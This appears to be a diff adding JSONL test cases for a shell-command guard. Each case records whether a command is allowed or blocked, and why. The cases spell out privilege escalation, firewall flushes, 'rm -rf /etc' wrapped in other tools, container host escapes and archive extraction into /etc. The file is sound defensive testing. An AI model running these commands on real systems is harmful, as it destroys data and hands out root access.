+{"command": "passwd root", "allowed": false, "rule": "access-preservation", "reason": "blocked: changing the root password", "tripwire": null}
+{"command": "passwd someuser", "allowed": true, "rule": "", "reason": "", "tripwire": null}
+{"command": "usermod -aG sudo evil", "allowed": false, "rule": "access-preservation", "reason": "blocked: adding a user to privileged group sudo", "tripwire": "user tool grants a privileged group"}
+{"command": "usermod --groups=docker evil", "allowed": false, "rule": "access-preservation", "reason": "blocked: adding a user to privileged group docker", "tripwire": "user tool grants a privileged group"}
+{"command": "useradd -o -u 0 evil", "allowed": false, "rule": "access-preservation", "reason": "blocked: duplicate-UID accounts are not permitted", "tripwire": null}
+{"command": "useradd -u0 evil", "allowed": false, "rule": "access-preservation", "reason": "blocked: creating or modifying a UID-0 account", "tripwire": null}
+{"command": "usermod --uid=0 evil", "allowed": false, "rule": "access-preservation", "reason": "blocked: creating or modifying a UID-0 account", "tripwire": null}
+{"command": "useradd -p '$6$hash' evil", "allowed": false, "rule": "access-preservation", "reason": "blocked: password-bearing account changes are not permitted", "tripwire": "user tool can set an account password"}
+{"command": "chpasswd", "allowed": false, "rule": "access-preservation", "reason": "blocked: chpasswd changes account passwords", "tripwire": "chpasswd can change account passwords"}
+{"command": "adduser evil sudo", "allowed": false, "rule": "access-preservation", "reason": "blocked: adding a user to a privileged group", "tripwire": null}
+{"command": "gpasswd -a evil wheel", "allowed": false, "rule": "access-preservation", "reason": "blocked: adding a user to a privileged group", "tripwire": null}
+{"command": "iptables -F", "allowed": false, "rule": "firewall", "reason": "blocked: flushing firewall rules can lock out the node", "tripwire": null}
+{"command": "nft flush ruleset", "allowed": false, "rule": "firewall", "reason": "blocked: flushing firewall rules can lock out the node", "tripwire": null}
+{"command": "nft -f /tmp/rules.nft", "allowed": false, "rule": "config-injection", "reason": "blocked: nft rule files can rewrite the firewall", "tripwire": "nft loads an arbitrary ruleset file"}
+{"command": "ufw status", "allowed": false, "rule": "untrusted-executable", "reason": "blocked: executable 'ufw' not found", "tripwire": null}
+{"command": "systemd-run --scope rm -rf /etc", "allowed": false, "rule": "denied-executable", "reason": "blocked: systemd-run is not permitted", "tripwire": null}
+{"command": "chroot / rm -rf /etc", "allowed": false, "rule": "denied-executable", "reason": "blocked: chroot is not permitted", "tripwire": null}
+{"command": "busybox rm -rf /etc", "allowed": false, "rule": "denied-executable", "reason": "blocked: busybox is not permitted", "tripwire": null}
+{"command": "unshare -m", "allowed": false, "rule": "denied-executable", "reason": "blocked: unshare is not permitted", "tripwire": null}
+{"command": "make -f /tmp/evil.mk", "allowed": false, "rule": "denied-executable", "reason": "blocked: make is not permitted", "tripwire": null}
+{"command": "mknod /tmp/sda b 8 0", "allowed": false, "rule": "denied-executable", "reason": "blocked: mknod is not permitted", "tripwire": null}
+{"command": "setcap cap_net_raw+ep /usr/bin/ping", "allowed": false, "rule": "denied-executable", "reason": "blocked: setcap is not permitted", "tripwire": null}
+{"command": "gdb -batch -ex run /bin/true", "allowed": false, "rule": "denied-executable", "reason": "blocked: gdb is not permitted", "tripwire": null}
+{"command": "strace -f rm -rf /etc", "allowed": false, "rule": "denied-executable", "reason": "blocked: strace is not permitted", "tripwire": null}
+{"command": "docker ps", "allowed": false, "rule": "denied-executable", "reason": "blocked: docker is not permitted", "tripwire": null}
+{"command": "docker run -v /:/host alpine rm -rf /host", "allowed": false, "rule": "denied-executable", "reason": "blocked: docker is not permitted", "tripwire": "container host mount of a protected path"}
+{"command": "docker run --privileged ubuntu", "allowed": false, "rule": "denied-executable", "reason": "blocked: docker is not permitted", "tripwire": "container host access (--privileged)"}
+{"command": "docker run -v /etc:/host ubuntu", "allowed": false, "rule": "denied-executable", "reason": "blocked: docker is not permitted", "tripwire": "container host mount of a protected path"}
+{"command": "docker run --pid host ubuntu", "allowed": false, "rule": "denied-executable", "reason": "blocked: docker is not permitted", "tripwire": "container host namespace (--pid)"}
+{"command": "podman run --pid=host ubuntu", "allowed": false, "rule": "denied-executable", "reason": "blocked: podman is not permitted", "tripwire": "container host access (--pid=host)"}
+{"command": "logsave /tmp/log rm -rf /", "allowed": false, "rule": "denied-executable", "reason": "blocked: logsave is not permitted", "tripwire": "logsave payload (protected-path: blocked: delete would modify protected path /)"}
+{"command": "unzip -o -d/etc /tmp/x.zip", "allowed": false, "rule": "protected-path", "reason": "blocked: unzip extraction target /etc is protected", "tripwire": "archive extraction targets a protected path"}
+{"command": "7z x -o/etc /tmp/x.7z", "allowed": false, "rule": "untrusted-executable", "reason": "blocked: executable '7z' not found", "tripwire": "archive extraction targets a protected path"}
+{"command": "cpio -id -D/etc < /tmp/x.cpio", "allowed": false, "rule": "untrusted-executable", "reason": "blocked: executable 'cpio' not found", "tripwire": "archive extraction targets a protected path"}
+{"command": "bsdtar -xf /tmp/x.tar -C/etc", "allowed": false, "rule": "untrusted-executable", "reason": "blocked: executable 'bsdtar' not found", "tripwire": "archive extraction targets a protected path"}
